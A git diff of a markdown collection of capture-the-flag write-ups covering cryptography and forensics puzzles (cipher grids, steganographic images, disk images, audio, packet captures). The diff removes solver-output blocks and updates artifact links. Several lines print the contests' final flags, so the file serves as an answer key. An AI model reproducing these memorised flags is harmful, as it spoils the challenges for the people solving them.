-   seg 08: f297-f322 ( 26 frames,  2.17s) mean= 29.3
-   seg 09: f323-f324 (  2 frames,  0.17s) mean= 10.5
-   seg 10: f325-f361 ( 37 frames,  3.08s) mean= 29.8
-   seg 11: f362-f363 (  2 frames,  0.17s) mean= 10.5
-   seg 12: f364-f396 ( 33 frames,  2.75s) mean= 30.5
-   seg 13: f397-f480 ( 84 frames,  7.00s) mean= 29.0
-   seg 14: f481-f482 (  2 frames,  0.17s) mean= 10.5
-   seg 15: f483-f509 ( 27 frames,  2.25s) mean= 29.5
-   seg 16: f510-f511 (  2 frames,  0.17s) mean= 10.5
-   seg 17: f512-f556 ( 45 frames,  3.75s) mean= 30.0
-   seg 18: f557-f558 (  2 frames,  0.17s) mean= 10.5
-   seg 19: f559-f590 ( 32 frames,  2.67s) mean= 29.7
-   seg 20: f591-f592 (  2 frames,  0.17s) mean= 10.5
-   seg 21: f593-f616 ( 24 frames,  2.00s) mean= 29.8
-   seg 22: f617-f618 (  2 frames,  0.17s) mean= 10.5
-   seg 23: f619-f657 ( 39 frames,  3.25s) mean= 29.7
-   seg 24: f658-f660 (  3 frames,  0.25s) mean= 10.5
-   seg 25: f661-f780 (120 frames, 10.00s) mean= 38.1
-```
-
 - Screenshot: Reconstruction And Flag (`./evidence/the-shifting-transmission/02-reconstruction-and-flag.png`)
 
 ### Step 3: Inspected representative frames and transcribed all 10 exposures.
 Representative frames read during the session: - `frame_0001.png` — Title card (`GREYHAVEN / RELAY ARCHIVE`, `THE SHIFTING TRANSMISSION`, `17 SEPT 2034`, `CASE GH-17`) - `frame_0050.png` — `RECOVERY PROTOCOL` - `frame_0140.png` — `OPERATOR LOG / ROW SEQUENCE` - `frame_0410.png` — `OPERATOR LOG / TRANSMISSION` - `frame_0700.png` — `FINAL...
 
-*Output (solver-output.txt):*
-```text
-Column-compatible configurations: 1
-Genuine plates and rotations: [('G9', 1), ('M1', 3), ('W2', 2), ('H5', 3), ('K6', 3), ('F2', 1), ('C3', 2), ('D8', 0)]
-Corrupted plates: ['B7', 'Q3']
-State order: ['C3', 'K6', 'F2', 'W2', 'H5', 'M1', 'D8', 'G9']
-  N Y C I F
-  K V X M W
-  L A G H Z
-  B D Q E U
-  S R P T O
-Raw plaintext: ASHESREMEMBEREVERYFOOTSTEPTHROUGHTHESNOW
-Words: ashes remember every footstep through the snow
-FLAG: BYPASS_CTF{ashes_remember_every_footstep_through_the_snow}
-```
-
 ### Step 4: Found the unique column-compatible 8-plate subset and orientations.
 Backtracking across all subsets of 8 out of 10 plates (fixing notched plates and testing all 4 rotations for unmarked plates) yielded **exactly one** valid configuration: Corrupted plates discarded: **`Q3`** and **`B7`**.
 
-*Output (Step Output):*
-```text
-Found 1 column-compatible 8-plate sets with rotations
-   [('G9', 1), ('M1', 3), ('W2', 2), ('H5', 3), ('K6', 3), ('F2', 1), ('C3', 2), ('D8', 0)]
-```
-
 ### Step 5: Reconstructed the 8-state row-walk order and full 5×5 master grid.
 Checking all `8! = 40,320` bijections from the 8 oriented plates to states `S0..S7` yielded **exactly one** consistent assignment, filling all 25 cells with zero missing letters:
-
-*Output (Step Output):*
-```text
-Found 1 valid state assignments!
-   State order (S0..S7): ['C3', 'K6', 'F2', 'W2', 'H5', 'M1', 'D8', 'G9']
-   Master grid:
-      N Y C I F
-      K V X M W
-      L A G H Z
-      B D Q E U
-      S R P T O
-   Known letters: 25/25
-   Missing letters: []
-```
 
 ### Step 6: Decrypted the 40-symbol ciphertext and verified by re-encryption.
 For each character at index `idx`, we used state `t = (idx // 5) % 8` and replaced the symbol at `(r, c)` with the symbol at `((r - 1) % 5, (c - 1) % 5)`. Output: Forward re-encryption round-trip check (`(r + 1) % 5, (c + 1) % 5`):
@@ -2825,13 +2432,6 @@ print('Words:', ' '.join(words))
 print('FLAG:', 'BYPASS_CTF{' + '_'.join(words) + '}')
 ```
 
-*Output (Step Output):*
-```text
-Raw plaintext: ASHESREMEMBEREVERYFOOTSTEPTHROUGHTHESNOW
-   Words: ashes remember every footstep through the snow
-   FLAG: BYPASS_CTF{ashes_remember_every_footstep_through_the_snow}
-```
-
 ## Verified Flag
 ```text
 BYPASS_CTF{ashes_remember_every_footstep_through_the_snow}
@@ -2932,7 +2532,7 @@ Systematic Cryptography analysis and verification resolved VANTAGE.
 ## Challenge Description
 > Decades after the outbreak, an abandoned FEDRA relay network continues to transmit fragmented recordings. The operators are long gone, but something within the corrupted signals has survived.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/when%20the%20network%20went%20dark)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Cryptography/when%20the%20network%20went%20dark/when_the_network_went_dark.zip)
 
 ## Triage & Core Vulnerability Summary
 The challenge generated twelve modular captures containing noisy linear observations of hidden structured profiles. The objective was to recover the shared hidden profile space and secret matrices from the captures, reconstruct the canonical strain vectors, derive the encryption key, and authenticate and decrypt the final transmission. The supplied generator uses twelve distinct prime moduli and generates a common set of 144 hidden profiles.
@@ -3073,7 +2673,7 @@ Deterministic verification across all Cryptography stages recovered When the Net
 ## Challenge Description
 > **A Photograph for Sarah** Among the belongings left behind in an abandoned house, Joel finds a contact sheet with paired photographs. Several of the exposures look distorted, while others have tiny differences that seem deliberate. Someone used the surviving image record to preserve a message that could not safely be written on paper.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/A%20Photograph%20of%20Sarah)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Forensics/A%20Photograph%20of%20Sarah/A_Photograph_for_Sarah.bmp)
 
 ## Triage & Core Vulnerability Summary
 The objective is to recover a hidden flag from a multi-stage forensic/steganographic BMP file. The image contains an embedded trailing payload (`PHOT4`) holding calibration metadata for 8 paired `19×19` grayscale image panels and a 21-page encrypted notebook (`sealed field notes`). Solving the BMP panels produces the initial 40-byte hex token, which decrypts page 1. Each subsequent page `1..20` is a self-contained algorithmic/forensic puzzle whose exact canonical answer decrypts the next page, culminating in page 21 containing the literal flag.
@@ -3090,39 +2690,6 @@ Inspecting `A_Photograph_for_Sarah.bmp` revealed a major discrepancy between the
 
 ### Step 2: Page 2 — Star Plate Similarity Registration
 - *Evidence:* `catalog.json` (1,100 stars), `plate.json` (98 detections, 5 unlabeled fiducials, 60 candidate IDs, `genuine_stars: 42`, `scale_bounds: [0.8, 2.4]`, `matching_tolerance: 4.0`).
-
-*Output (notebook-output.txt):*
-```text
-Notebook pages: 21
-Recovered canonical answers: 20
-Mode: cached-answer replay
-
-Page 01:  526458 bytes | SHA256 VERIFIED
-Page 02:   24625 bytes | SHA256 VERIFIED
-Page 03:   15028 bytes | SHA256 VERIFIED
-Page 04:  117011 bytes | SHA256 VERIFIED
-Page 05:    2582 bytes | SHA256 VERIFIED
-Page 06:   10313 bytes | SHA256 VERIFIED
-Page 07:   11767 bytes | SHA256 VERIFIED
-Page 08:    7583 bytes | SHA256 VERIFIED
-Page 09:    3232 bytes | SHA256 VERIFIED
-Page 10:    4178 bytes | SHA256 VERIFIED
-Page 11:    1859 bytes | SHA256 VERIFIED
-Page 12:    5029 bytes | SHA256 VERIFIED
-Page 13:     989 bytes | SHA256 VERIFIED
-Page 14:    6266 bytes | SHA256 VERIFIED
-Page 15:   38459 bytes | SHA256 VERIFIED
-Page 16:    7325 bytes | SHA256 VERIFIED
-Page 17:   63344 bytes | SHA256 VERIFIED
-Page 18:    1634 bytes | SHA256 VERIFIED
-Page 19:   70087 bytes | SHA256 VERIFIED
-Page 20:    3885 bytes | SHA256 VERIFIED
-Page 21:      43 bytes | SHA256 VERIFIED
-
-Final SHA256: aedc7cff84167c710e65194061edc26d6794fb38c1f3ca672256e79596cd4c3c
-All 21 notebook pages verified.
-FLAG: BYPASS_CTF{4_m3m0ry_7h3_w0rld_c4nn07_3r453}
-```
 
 - Screenshot: Native Token Recovery (`./evidence/a-photograph-of-sarah/02-native-token-recovery.png`)
 
@@ -3168,7 +2735,7 @@ Deterministic verification across all Forensics stages recovered A Photograph of
 ## Challenge Description
 > `Ashen_Testament.img` is a custom 512-byte-sector forensic disk image containing two sequential layers: 1. **Layer 1 (`ASHN2` / `CLK2` / `HIX2` / `PLF2`):** A dual-medium, clock-offset, hash-chained record log (with decoy forks and...
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/Ashen%20Testament)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Forensics/Ashen%20Testament/Ashen_Testament.img)
 
 ## Triage & Core Vulnerability Summary
 `Ashen_Testament.img` is a custom 512-byte-sector forensic disk image containing two sequential layers: 1. **Layer 1 (`ASHN2` / `CLK2` / `HIX2` / `PLF2`):** A dual-medium, clock-offset, hash-chained record log (with decoy forks and corrupted sectors) that hides a zlib-compressed dispatch token (`DISPATCH-...`). 2. **Layer 2 (`PLV4` / `PLX4` / `PLR4`):** A 55-stage chained archive where each `PLX4` stream is encrypted by XORing with `SHAKE256("AT" || u32be(sequence) || previous)` and zlib-compressed.
@@ -3186,64 +2753,10 @@ Running `file` and `ls -lh` showed `Ashen_Testament.img` is a `2.3M` raw binary 
 ### Step 2: Initial Observations
 Running `file` and `ls -lh` showed `Ashen_Testament.img` is a `2.3M` raw binary file (`data`). Dumping the first 512 bytes with `xxd -l 512` revealed a custom `ASHN2` header with a 32-byte digest and an inline format specification: Scanning 4-byte sector...
 
-*Output (dispatch-output.txt):*
-```text
-=== HASH-CHAIN RECONSTRUCTION ===
-Recovered clock offsets: {0: 4311, 1: 6340}
-SHA256-verified records: 120
-Trusted chain length: 24
-Terminal digest: d476099a08e7d7b90ee997a85f99508132c27156ca891c4192d253d6b1c50f88
-Data sequences: [3, 9, 17]
-Data chunks: 3
-Zlib decompression: PASSED
-
-Recovered dispatch: DISPATCH-84FB9CCE9CC18DAB6F7C19E1EE1869C4F111ABEA6723CC54
-```
-
 - Screenshot: Sector Clock Calibration (`./evidence/ashen-testament/02-sector-clock-calibration.png`)
 
 ### Step 3: Technical Analysis
 1. **Layer 1 (`ASHN2` Chain):** - `CLK2` gave `diff = local - reference` constant on 12/15 readings per medium (`+4311` on medium 0, `+6340` on medium 1), with 3 outliers per medium.
-
-*Output (solver-output.txt):*
-```text
-=== PLX4 ARCHIVE REASSEMBLY ===
-Complete streams: 55
-Total ciphertext bytes: 1265732
-Initial dispatch verification: PASSED
-Mode: original cached-answer replay
-
-Stage 01: 2 records | DECRYPTED
-Stage 02: 2 records | DECRYPTED
-Stage 03: 2 records | DECRYPTED
-Stage 04: 2 records | DECRYPTED
-Stage 05: 2 records | DECRYPTED
-Stage 06: 2 records | DECRYPTED
-Stage 07: 2 records | DECRYPTED
-Stage 08: 2 records | DECRYPTED
-Stage 09: 2 records | DECRYPTED
-Stage 10: 2 records | DECRYPTED
-Stage 11: 2 records | DECRYPTED
-Stage 12: 2 records | DECRYPTED
-Stage 13: 2 records | DECRYPTED
-Stage 14: 2 records | DECRYPTED
-Stage 15: 2 records | DECRYPTED
-Stage 16: 2 records | DECRYPTED
-Stage 17: 2 records | DECRYPTED
-Stage 18: 2 records | DECRYPTED
-Stage 19: 2 records | DECRYPTED
-Stage 20: 2 records | DECRYPTED
-Stage 21: 2 records | DECRYPTED
-Stage 22: 2 records | DECRYPTED
-Stage 23: 2 records | DECRYPTED
-Stage 24: 2 records | DECRYPTED
-Stage 25: 2 records | DECRYPTED
-Stage 26: 2 records | DECRYPTED
-Stage 27: 2 records | DECRYPTED
-Stage 28: 2 records | DECRYPTED
-Stage 29: 2 records | DECRYPTED
-... (output truncated; see full log in repo)
-```
 
 - Screenshot: Hash Chain Dispatch (`./evidence/ashen-testament/03-hash-chain-dispatch.png`)
 
@@ -3463,7 +2976,7 @@ Deterministic verification across all Forensics stages recovered Ashen Testament
 ## Challenge Description
 > 3.1 Read-Only Triage & Three Nested SQLite Volumes Forensic hygiene begins by opening Boston_Ash_Archive.sqlite strictly in read-only mode (or working on verified copies) so original timestamps, WAL/journal artifacts, and carved fragments remain untouched.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/boston-ash-archive)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Forensics/boston-ash-archive/Boston_Ash_Archive.sqlite)
 
 ## Triage & Core Vulnerability Summary
 3.1 Read-Only Triage & Three Nested SQLite Volumes Forensic hygiene begins by opening Boston_Ash_Archive.sqlite strictly in read-only mode (or working on verified copies) so original timestamps, WAL/journal artifacts, and carved fragments remain untouched. Enumerating all tables, hidden metadata entries, and embedded binary blobs reveals three nested SQLite volumes that must be reconstructed in order: Volume 1 (GF(256) Reed-Solomon): Damaged archive sectors are repaired using GF(256) Reed-Solomon decoding, restoring a valid SQLite header and...
@@ -3544,7 +3057,7 @@ Systematic Forensics analysis and verification resolved Crosstalk.
 ## Challenge Description
 > When Boston’s quarantine zone lost power, FEDRA personnel abandoned a storage device containing their final operational records. Parts of the device are unreadable, while other sections contain overlapping copies of the same information. A surviving record of the last completed operation may still exist among the damaged blocks.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/Fedra%20blackout%20logs)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Forensics/Fedra%20blackout%20logs/FEDRA_Blackout_Logs.img)
 
 ## Triage & Core Vulnerability Summary
 `FEDRA_Blackout_Logs.img` is a three-layer forensic container: 1. **`BLKCAP7` outer disk image**: 1,383 CRC32-protected `BSEC` records with bit-permuted/XOR-masked 16-bit sector tags, a 3-level JSON metadata tree (`kind 5` → `kind 4` → `kind 3`), and 205 RAID-5-style XOR-parity extents (`kind 1` data / `kind 2` parity). Reconstructing the extents and zlib-inflating yields a 1,062,912-byte `BLKT2` image. 2.
@@ -3562,91 +3075,15 @@ File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree
 ### Step 2: Challenge Overview
 `FEDRA_Blackout_Logs.img` is a three-layer forensic container: 1. **`BLKCAP7` outer disk image**: 1,383 CRC32-protected `BSEC` records with bit-permuted/XOR-masked 16-bit sector tags, a 3-level JSON metadata tree (`kind 5` → `kind 4` → `kind 3`), and 205...
 
-*Output (dispatch-output.txt):*
-```text
-Offsets: {0: 7935, 1: 13065}
-Total matched HIX2 records: 120 (unique seqs: 24)
-Starts (prev not in all_shas): [(0, '0000000000000000'), (0, '0000000000000000'), (0, '0000000000000000'), (0, '0000000000000000'), (0, '0000000000000000')]
-Root sha: 3221ea29d868297cddec15cd376686cda5a641b91a19a1df991cfb64d50f91c7
-Starts match root_sha? [False, False, False, False, False]
-Chain length: 24
-  seq 23: tag=b':' payload=b':U\xb8\xc6\xcc6\xde\xa0\xda (\xe7\xe1\x85\x91\xc7\x1b\xb6\xd29\xee\xf9\xd6|\x16\x86\xd9\xa4Z\xff\xcb\x84'
-Data chunks: 3 (keys: [0, 1, 2])
-Notations (20):
-  seq 0: '\x00\x0fs*uY\x0br���c�~�������o�\x08�B��\x01�5'
-  seq 1: 'ix��\x1a�O��!\x08\x08��b�\x103�\x1f}��\x1f\x13�ĵ�Y�'
-  seq 2: '��G\x19\x130�n�E�\x00�\nO\x1f�ȿ^�`d��hx�\x0b7j'
-  seq 4: '����\x1a\x1a�\x11���[��U*��g͏��oX�70�%'
-  seq 5: '�ȩ\x1a\U0005e0b96\x07r�c\x04�T7]��Ƨ\x05�ނ�W_\x7f8'
-  seq 6: '��\x06Ex %��RL��qF\x0c�\x07��_�`{��z�?>�'
-  seq 7: '�\x08f\x02v��3\x1c\x116j���:�-�&�t�\\]k��S�~'
-  seq 8: '��\x0c\x12�*\x01=��rX�2��4���`\x1c]#���i�\x1a'
-  seq 10: '\x16�i�!�ߥ��\x12�ad��ʱ�Ǒ|��y @��h�'
-  seq 11: "'`�78MD'�Y\x03Tơ�@�������|�y�:K'�"
-  seq 12: '6x����mB�G?x�\x14�Ö[�\x18��Gjȿ�4B\x10'
-  seq 13: '�\x0c�(p8��\x1f�U�)n�R\x01�A!�H�r�v��!6'
-  seq 14: '̀�dV\x13J�bh��\x05��]<\x14�\t��\n�`���\x03��'
-  seq 15: '�j\x06q�V�\x086����\x18\x03Ҙ�@m\x07�B5=��=m��'
-  seq 16: '&��\x1c\n��w\x0e\x05��(\x1d�\x15�DI<�`���p>\x175�\x16'
-  seq 18: 'J�/ќ\x11"&\n�t�Q����%�ހ����b\x08��0�'
-  seq 19: '\x0eO\x01\x0fXY�"��\x1b��+*� wI��������P�?\x0e'
-  seq 20: '��۬\x0e�8��"j���7��ʷL\x7f\x1e�z�\x1d���-�'
-  seq 21: '�<��w� {�:#j\x02�u���r��щ�>���\\�'
-  seq 22: '��5U���n�\x14��4k���Wo\x16]soк�\x173l7'
-Compressed len: 62
-
-=== Decompressed BLKT2 stream (57 bytes) ===
-DISPATCH-6B135D94C2FF86ABE173F6AAD456048318C448D4A7F0D180
-```
-
 - Screenshot: Parity Archive Reconstruction (`./evidence/fedra-blackout-logs/02-parity-archive-reconstruction.png`)
 
 ### Step 3: Initial Observations
 1. Inspecting the image with `file` and `xxd -l 512` revealed the magic header `BLKCAP7\x00` followed by two little-endian `uint32` values (`hdr_len = 1981`, `rec_count = 1383`) and a JSON manifest describing the record layout, calibration pairs, root...
 
-*Output (reconstruction-output.txt):*
-```text
-All 205 extents verified! (205 reconstructed via XOR parity)
-Decompressed size: 1062912, SHA256: e112673d77a2b61c21d073b6b7a22013b4f11441e722356f6b087df7a8518fc9
-Archive SHA256 MATCHED!
-```
-
 - Screenshot: Clock Chain Dispatch (`./evidence/fedra-blackout-logs/03-clock-chain-dispatch.png`)
 
 ### Step 4: Technical Analysis
 - **Layer 1 (`BLKCAP7` Tag Wiring & Parity Extents):** Each `BSEC` record is 1,040 bytes: `magic(4) | physical_tag(uint16le) | generation(uint16le) | kind(uint8) | reserved(uint8) | body_size(uint16le) | body(1024) | crc32le(4)`.
-
-*Output (solver-output.txt):*
-```text
-=== PLX4 ARCHIVE ===
-Complete sequences: 17
-Valid unique parts: 400
-Mode: cached-answer replay
-
-Sequence 01: 2 records | DECRYPTED
-Sequence 02: 2 records | DECRYPTED
-Sequence 03: 2 records | DECRYPTED
-Sequence 04: 2 records | DECRYPTED
-Sequence 05: 2 records | DECRYPTED
-Sequence 06: 2 records | DECRYPTED
-Sequence 07: 2 records | DECRYPTED
-Sequence 08: 2 records | DECRYPTED
-Sequence 09: 2 records | DECRYPTED
-Sequence 10: 2 records | DECRYPTED
-Sequence 11: 2 records | DECRYPTED
-Sequence 12: 2 records | DECRYPTED
-Sequence 13: 2 records | DECRYPTED
-Sequence 14: 2 records | DECRYPTED
-Sequence 15: 2 records | DECRYPTED
-Sequence 16: 2 records | DECRYPTED
-
-Technical records decrypted: 32
-Rec 0 VERIFIED: XAYQFMDN5V677LJHENZ3JUNXVXZ6NRW5ETE4II7MPW4BX2OL
-Rec 1 VERIFIED: VT24CKBJ2LNPJBWCO7JPXGWTBYCG4XTKSSUTZ3KA42BAKB3I
-
-=== UNLOCKING SEQ 17 (FINAL FLAG!) ===
-BYPASS_CTF{7h3_c17y_n3v3r_w0k3}
-```
 
 - Screenshot: Archive Flag Recovery (`./evidence/fedra-blackout-logs/04-archive-flag-recovery.png`)
 
@@ -3715,7 +3152,7 @@ Deterministic verification across all Forensics stages recovered FEDRA Blackout 
 ## Challenge Description
 > Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): SNTRAIL1 23×23 Panels, BMF3 Dispatch & 19-Packet SHAKE256 Chain. Figure 5.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/firefly-darkroom)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Forensics/firefly-darkroom/Firefly_Darkroom.bmp)
 
 ## Triage & Core Vulnerability Summary
 Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): SNTRAIL1 23×23 Panels, BMF3 Dispatch & 19-Packet SHAKE256 Chain. Figure 5.2 — User-Provided Verification Screenshot showing the confirmed flag.
@@ -3830,7 +3267,7 @@ Systematic Forensics analysis and verification resolved GreyHaven: The Last Evac
 ## Challenge Description
 > A portable recorder recovered from a deserted cabin contains a series of short tones interspersed with unfamiliar calibration sounds. Tommy suspects the recording was used to carry a message rather than music. The original transmission appears to have survived, even though its timing and channels no longer sound as expected.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/Joels%20tuning%20fork)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Forensics/Joels%20tuning%20fork/Joels_Tuning_Fork.wav)
 
 ## Triage & Core Vulnerability Summary
 The challenge provides a mono 16-bit PCM WAV file whose `RIFF` container hides a custom `qCFG` metadata chunk (371,097 bytes). Recovering the flag requires two stages: 1. **Audio calibration and deconvolution:** Extract the 5-tap causal FIR filter impulse response from the first 32 calibration samples, deconvolve 6 modulated bursts (`two-tone`, `phase`, `chirp`, `position`, `amplitude`, `parallel`), invert each burst's affine nibble mapping, and assemble a 48-byte lowercase-hex native token. 2.
@@ -3847,51 +3284,15 @@ Command executed: Output: RIFF chunk enumeration revealed `qCFG` at offset `2625
 ls -la .user_uploaded && file *
 ```
 
-*Output (Step Output):*
-```text
--rw-r--r-- 1 gulshan gulshan 397358 Dec 27 03:02 uploaded_media_1798320723993.wav
-   uploaded_media_1798320723993.wav: RIFF (little-endian) data, WAVE audio, Microsoft PCM, 16 bit, mono 16000 Hz
-```
-
 - Screenshot: Wav Hidden Metadata (`./evidence/joel-s-tuning-fork/01-wav-hidden-metadata.png`)
 
 ### Step 2: Parse `qCFG` JSON.
 Confirmed 6 bursts:
 
-*Output (solver-output.txt):*
-```text
-=== NOTEBOOK REPLAY ===
-Page 01: SHA256 VERIFIED
-Page 14: SHA256 VERIFIED
-Page 15: 93 CRC-valid decodings; 29 blocks; archive SHA256 MATCHED
-Page 16: SHA256 VERIFIED
-Page 18: SHA256 VERIFIED
-Page 19: SHA256 VERIFIED
-
-=== FINAL FLAG ===
-BYPASS_CTF{qu137_57r1n95_571ll_51n9}
-All 19 page digests verified.
-```
-
 - Screenshot: Audio Token Recovery (`./evidence/joel-s-tuning-fork/02-audio-token-recovery.png`)
 
 ### Step 3: Deconvolve all 6 bursts and recover the native token.
 Output: Using `TOKEN` as `previous_answer` decrypted Page 1 and passed its SHA-256 check.
-
-*Output (Step Output):*
-```text
-First 16 samples: [ 400.    0. -100.    0.  200.    0.    0.    0.    0.    0.    0.    0.
-       0.    0.    0.    0.]
-   Estimated h: [ 4.  0. -1.  0.  2.]
-   Remaining cal samples (5..32) max abs: 0.0
-   Burst 0 (two-tone ): a= 3 b= 8 worst_rmse=0.31 min_gap=599.64 ks=[11, 4, 6] bytes=320f4b2765286139
-   Burst 1 (phase    ): a= 5 b=10 worst_rmse=0.29 min_gap=330.79 ks=[15, 14, 12] bytes=53d8a6f4e8dd1b69
-   Burst 2 (chirp    ): a= 7 b= 0 worst_rmse=0.30 min_gap=949.15 ks=[7, 12, 6] bytes=a866d29fc01c840e
-   Burst 3 (position ): a= 9 b= 1 worst_rmse=0.00 min_gap=487.90 ks=[10, 5, 11] bytes=24f1b6bacaeefd10
-   Burst 4 (amplitude): a= 7 b=14 worst_rmse=0.32 min_gap=105.56 ks=[5, 10, 4] bytes=cf3a8e4231bdbe26
-   Burst 5 (parallel ): a= 7 b= 6 worst_rmse=0.29 min_gap=423.90 ks=[13, 2, 12] bytes=2bddca1a0f8779b3
-   TOKEN: 320f4b276528613953d8a6f4e8dd1b69a866d29fc01c840e24f1b6bacaeefd10cf3a8e4231bdbe262bddca1a0f8779b3
-```
 
 - Screenshot: Notebook Flag Recovery (`./evidence/joel-s-tuning-fork/03-notebook-flag-recovery.png`)
 
@@ -4041,7 +3442,7 @@ Deterministic verification across all Forensics stages recovered Joel's Tuning F
 ## Challenge Description
 > **Last Light Dispatch** — **200** The final exchange between two quarantine-zone relay stations was recovered from a damaged field recorder. Neither station answered again.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/last%20light%20dispatch)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Forensics/last%20light%20dispatch/Last_Light_Dispatch.pcap)
 
 ## Triage & Core Vulnerability Summary
 The capture contains a damaged, IPv4-fragmented UDP transmission encoding a 55-stage hash-chained archive sequence. The first stage is controlled by a plaintext JSON descriptor (`LDC3`) and a CRC-protected anchor dispatch (`LDP3`). Archives 1 through 54 each contain two `LNP3`-wrapped JSON puzzle records drawn from 94 distinct problem types (combinatorial optimization, signal processing, DSP/audio decoding, finite-field algebra, binary/image forensics, graph theory, grammar induction, and reversible VM reversal).
@@ -4059,90 +3460,10 @@ The capture contains a damaged, IPv4-fragmented UDP transmission encoding a 55-s
 ### Step 2: Initial Observations
 1. `Last_Light_Dispatch.pcap` is a standard little-endian PCAP v2.4 file (`magic=0xa1b2c3d4`, `link=1` Ethernet, `snaplen=65535`) containing **4,104** Ethernet frames. 2.
 
-*Output (extraction-output.txt):*
-```text
-Verified LDP3 anchor: DISPATCH-D8CB3FBE116CBED3C87543FE3C9C0D44580C54298F89AC54
-LDA3 archives: 55 (1..55), multi-valid-crc parts: 0
-
-Archive 1: 2 records
-{
-  "record": "Latent Channel",
-  "specification": "A monitoring decoder assigns one hidden state per observation. Transition i to j costs transition_cost[i][j]; assigning observed symbol o to state j costs emission_cost[j][o]. The predecessor before observation zero is start and the final hidden state must equal terminal. Minimize total cost, resolving ties by the lexicographically smallest full state path.\n\nCanonical answer: optimum decimal cost, `|`, full hidden-state label sequence using the supplied state alphabet.",
-  "observations": [
-    {
-      "name": "automaton.json",
-      "json": {
-        "states": "ABCDEFGH",
-        "transition_cost": [
-          [
-            3,
-            5,
-            4,
-            3,
-            6,
-            1,
-            2,
-            1
-          ],
-          [
-            7,
-            4,
-            2,
-            1,
-            1,
-            1,
-            2,
-            2
-          ],
-          [
-            5,
-... (output truncated; see full log in repo)
-```
-
 - Screenshot: Udp Reassembly Dispatch (`./evidence/last-light-dispatch/02-udp-reassembly-dispatch.png`)
 
 ### Step 3: Technical Analysis
 The `LDC3` control record specifies the entire wire format and decryption chain: Key protocol properties that made recovery deterministic: - **IPv4 Fragment Reassembly:** Each fragmented UDP datagram is split across two IPv4 fragments sharing an IP ID, often...
-
-*Output (solver-output.txt):*
-```text
-seq= 1 CACHED: ['Latent Channel', 'Masked Parity Volume']
-seq= 2 CACHED: ['Fragmented Seating', 'Interference Spectrum']
-seq= 3 CACHED: ['Meridian Ash: Broken Datum', 'Broken Telegraph: Lost Codebook']
-seq= 4 CACHED: ['Projection Calc', 'Glass Orchard: False Plates']
-seq= 5 CACHED: ['Clockwork Oracle: Scrambled Register Bus', 'Resonance Kernel']
-seq= 6 CACHED: ['Sealed Cargo', 'Unwritten Parities']
-seq= 7 CACHED: ['Residue Chronicle', 'Blackout Timetable']
-seq= 8 CACHED: ['Drift Register', 'Mosaic of Salt: Damaged Tesserae']
-seq= 9 CACHED: ['Coupled Placement', 'Overlapping Export']
-seq=10 CACHED: ['Violet Transit: Curfew Network', 'Circular Multiplication']
-seq=11 CACHED: ['Polyform Foundry', 'Numbered Shares']
-seq=12 CACHED: ['Frozen Recurrence', 'Parity Cathedral: Twin Choirs']
-seq=13 CACHED: ['Rational Refraction', 'Mutual Preference']
-seq=14 CACHED: ['Packed Oracle', 'Exponent Ledger']
-seq=15 CACHED: ['Perspective Survey', 'Scarred Inscription']
-seq=16 CACHED: ['Congruence Matrix', 'Prism Matrix']
-seq=17 CACHED: ['Feedback Alphabet', 'State Echo']
-seq=18 CACHED: ['Field of Mirrors', 'Postfix Scriptorium']
-seq=19 CACHED: ['Ghost Instrument: Coupled Sensors', 'Trellis Echo']
-seq=20 CACHED: ['Red Dispatch: Shared Rig', 'Sheared Codebook']
-seq=21 CACHED: ['Hidden Dendrite', 'Fragment Pool']
-seq=22 CACHED: ['Signed Road Register', 'Serpentine Film']
-seq=23 CACHED: ['Interaction Ghost', 'Relative Datum']
-seq=24 CACHED: ['Phantom Choir: Detuned Pilot', 'Carved Record Trail']
-seq=25 CACHED: ['Factory Interlock', 'Redundant Delta Log']
-seq=26 CACHED: ['Sequence Alignment', 'Single-Pass Itinerary']
-seq=27 CACHED: ['Causal Order', 'Rotated Bit Bus']
-seq=28 CACHED: ['Column Cipher', 'Textile Codec']
-seq=29 CACHED: ['Network Projection', 'Nonlinear Parity']
-seq=30 CACHED: ['State Bus', 'Matching Vault']
-seq=31 CACHED: ['Triangular Function', 'Reversible Loom']
-seq=32 CACHED: ['Quiet Carrier: Overlapping Frames', 'Adjacent Powers']
-seq=33 CACHED: ['Balanced Severance', 'Anonymous Erasure Rows']
-seq=34 CACHED: ['Last Logbook: Anonymous Media', 'Composite Register']
-seq=35 CACHED: ['Residue Mirror', 'Sable Grammar: Fractured Dialects']
-... (output truncated; see full log in repo)
-```
 
 - Screenshot: Archive Flag Recovery (`./evidence/last-light-dispatch/03-archive-flag-recovery.png`)
 
@@ -4359,7 +3680,7 @@ Deterministic verification across all Forensics stages recovered Last Light Disp
 ## Challenge Description
 > **150** In the ruined corridors of Saint Mary's Hospital, a Firefly recorder preserves a sequence of damaged diagnostic sweeps. Its technicians recorded an experiment in the relationships between their original signals before sealing a final message. The surviving recording is all that remains. Recover what the waves remember.
 
